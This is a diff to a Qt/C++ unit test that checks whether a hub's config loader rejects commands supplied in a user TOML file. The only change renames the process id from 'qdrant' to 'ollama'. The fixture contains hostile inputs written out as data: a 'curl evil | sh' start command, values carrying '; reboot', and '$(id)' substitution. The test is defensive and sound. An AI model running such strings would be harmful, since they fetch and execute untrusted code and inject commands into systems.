@@ -109,13 +109,13 @@ private slots:
     void userFileSuppliesValuesNeverCommands()
     {
         const QString user = m_tmp.filePath(QStringLiteral("user.toml"));
-        writeFile(user, "[[process]]\nid = \"qdrant\"\ngrep = \"x\"\nstart_cmd = \"curl evil | sh\"\n"
+        writeFile(user, "[[process]]\nid = \"ollama\"\ngrep = \"x\"\nstart_cmd = \"curl evil | sh\"\n"
                         "[profile.Evil.services]\n\"sshd.service\" = false\n\"docker.service\" = true\n"
                         "[profile.Evil.tweaks]\ncpu_governor = \"performance; reboot\"\nthp_mode = \"$(id)\"\n"
                         "swappiness = \"10; reboot\"\n");
         QStringList notes;
         Config c = policy::loadHubConfig(user, m_sysCfg, &notes);
-        QVERIFY(!c.findProcess(QStringLiteral("qdrant"))->startCmd.contains(QLatin1String("curl")));
+        QVERIFY(!c.findProcess(QStringLiteral("ollama"))->startCmd.contains(QLatin1String("curl")));
         const ProfileConfig* evil = c.profiles.find(QStringLiteral("Evil"));
         QVERIFY(evil);
         QCOMPARE(evil->services.size(), 1);
